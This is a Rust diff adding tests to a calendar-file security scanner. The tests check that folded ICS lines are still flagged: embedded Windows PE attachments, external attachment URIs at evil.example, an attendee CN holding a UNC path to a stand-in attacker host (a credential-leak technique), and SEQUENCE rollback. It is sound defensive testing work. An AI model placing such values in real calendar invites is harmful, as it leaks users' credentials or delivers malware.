@@ -943,6 +943,31 @@ END:VCALENDAR"#;
         CalendarGuard
     }
 
+    fn ics_with_line(line: &str) -> String {
+        format!("BEGIN:VCALENDAR\r\nBEGIN:VEVENT\r\n{line}\r\nEND:VEVENT\r\nEND:VCALENDAR")
+    }
+
+    fn fold_line_once(line: &str, pos: usize) -> String {
+        assert!(line.is_ascii());
+        format!("{}\r\n {}", &line[..pos], &line[pos..])
+    }
+
+    fn fold_line_every(line: &str, chunk: usize) -> String {
+        assert!(line.is_ascii());
+        let mut folded = String::new();
+        for (idx, ch) in line.chars().enumerate() {
+            if idx > 0 && idx % chunk == 0 {
+                if idx / chunk % 2 == 0 {
+                    folded.push_str("\r\n ");
+                } else {
+                    folded.push_str("\r\n\t");
+                }
+            }
+            folded.push(ch);
+        }
+        folded
+    }
+
     #[test]
     fn folded_description_continuation_preserves_urgency_keyword() {
         let g = guard();
@@ -1372,6 +1397,65 @@ END:VCALENDAR"#;
         );
     }
 
+    #[test]
+    fn folded_attach_binary_detection_is_invariant_across_fold_positions() {
+        let g = guard();
+        let line = "ATTACH;ENCODING=BASE64;VALUE=BINARY:TVqQAAMAAAAEAAAA//8AALgAAAAAAAAA";
+        for pos in 1..line.len() {
+            let ics = ics_with_line(&fold_line_once(line, pos));
+            let scan = g.analyze(&ics);
+            assert!(
+                scan.risks
+                    .iter()
+                    .any(|r| matches!(r, CalendarRisk::EmbeddedBinaryAttachment { .. })),
+                "byte {pos} で fold された base64 ATTACH が検出されるべき: {:?}",
+                scan.risks
+            );
+        }
+
+        let ics = ics_with_line(&fold_line_every(line, 5));
+        let scan = g.analyze(&ics);
+        assert!(
+            scan.risks.iter().any(
+                |r| matches!(r, CalendarRisk::EmbeddedBinaryAttachment { kind, .. } if kind.contains("Windows PE"))
+            ),
+            "space/tab を混ぜた多重 fold の base64 ATTACH も PE 判定されるべき: {:?}",
+            scan.risks
+        );
+    }
+
+    #[test]
+    fn folded_attach_uri_detection_is_invariant_across_fold_positions() {
+        let g = guard();
+        let lines = [
+            "ATTACH;FMTTYPE=image/png;VALUE=URI:https://evil.example/qr.png",
+            "ATTACH:https://evil.example/qr.png",
+        ];
+        for line in lines {
+            for pos in 1..line.len() {
+                let ics = ics_with_line(&fold_line_once(line, pos));
+                let scan = g.analyze(&ics);
+                assert!(
+                    scan.risks.iter().any(
+                        |r| matches!(r, CalendarRisk::ExternalAttachUri { uri } if uri == "https://evil.example/qr.png")
+                    ),
+                    "byte {pos} で fold された URI ATTACH が完全な値で検出されるべき: {line} — {:?}",
+                    scan.risks
+                );
+            }
+
+            let ics = ics_with_line(&fold_line_every(line, 7));
+            let scan = g.analyze(&ics);
+            assert!(
+                scan.risks.iter().any(
+                    |r| matches!(r, CalendarRisk::ExternalAttachUri { uri } if uri == "https://evil.example/qr.png")
+                ),
+                "space/tab を混ぜた多重 fold の URI ATTACH も完全な値で検出されるべき: {line} — {:?}",
+                scan.risks
+            );
+        }
+    }
+
     // ──────────────────────────────────────────────────────────────────
     // ATTENDEE CN UNC パス検出 (CVE-2023-35636 型)
     // ──────────────────────────────────────────────────────────────────
@@ -1493,6 +1577,33 @@ END:VCALENDAR"#;
         }
     }
 
+    #[test]
+    fn folded_attendee_cn_detection_is_invariant_across_fold_positions() {
+        let g = guard();
+        let line = r#"ATTENDEE;CN="\\attacker.com\share":mailto:victim@example.com"#;
+        for pos in 1..line.len() {
+            let ics = ics_with_line(&fold_line_once(line, pos));
+            let scan = g.analyze(&ics);
+            assert!(
+                scan.risks
+                    .iter()
+                    .any(|r| matches!(r, CalendarRisk::UncPathInAttendeeCn { .. })),
+                "byte {pos} で fold された CN の UNC パスが検出されるべき: {:?}",
+                scan.risks
+            );
+        }
+
+        let ics = ics_with_line(&fold_line_every(line, 6));
+        let scan = g.analyze(&ics);
+        assert!(
+            scan.risks
+                .iter()
+                .any(|r| matches!(r, CalendarRisk::UncPathInAttendeeCn { .. })),
+            "space/tab を混ぜた多重 fold の CN UNC も検出されるべき: {:?}",
+            scan.risks
+        );
+    }
+
     // ──────────────────────────────────────────────────────────────────
     // SEQUENCE 単調性チェック
     // ──────────────────────────────────────────────────────────────────
@@ -1566,6 +1677,48 @@ END:VCALENDAR"#;
             risk.is_none(),
             "fold 境界を跨ぐ数字は連結し SEQUENCE:12 として扱うべき: {risk:?}"
         );
+    }
+
+    #[test]
+    fn folded_sequence_detection_is_invariant_across_fold_positions() {
+        let line = "SEQUENCE:2";
+        for pos in 1..line.len() {
+            let content = ics_with_line(&fold_line_once(line, pos));
+            let risk = check_sequence_monotonicity(&content, 5);
+            assert!(
+                matches!(
+                    risk,
+                    Some(CalendarRisk::SequenceNotMonotonic {
+                        received: 2,
+                        expected_min: 5
+                    })
+                ),
+                "byte {pos} で fold された SEQUENCE:2 は後退判定されるべき: {risk:?}"
+            );
+        }
+
+        let content = ics_with_line(&fold_line_every(line, 3));
+        let risk = check_sequence_monotonicity(&content, 5);
+        assert!(
+            matches!(
+                risk,
+                Some(CalendarRisk::SequenceNotMonotonic {
+                    received: 2,
+                    expected_min: 5
+                })
+            ),
+            "space/tab を混ぜた多重 fold の SEQUENCE:2 も後退判定されるべき: {risk:?}"
+        );
+
+        let safe_line = "SEQUENCE:12";
+        for pos in 1..safe_line.len() {
+            let content = ics_with_line(&fold_line_once(safe_line, pos));
+            let risk = check_sequence_monotonicity(&content, 5);
+            assert!(
+                risk.is_none(),
+                "byte {pos} で fold された SEQUENCE:12 を分断して後退扱いしないべき: {risk:?}"
+            );
+        }
     }
 
     // ──────────────────────────────────────────────────────────────────
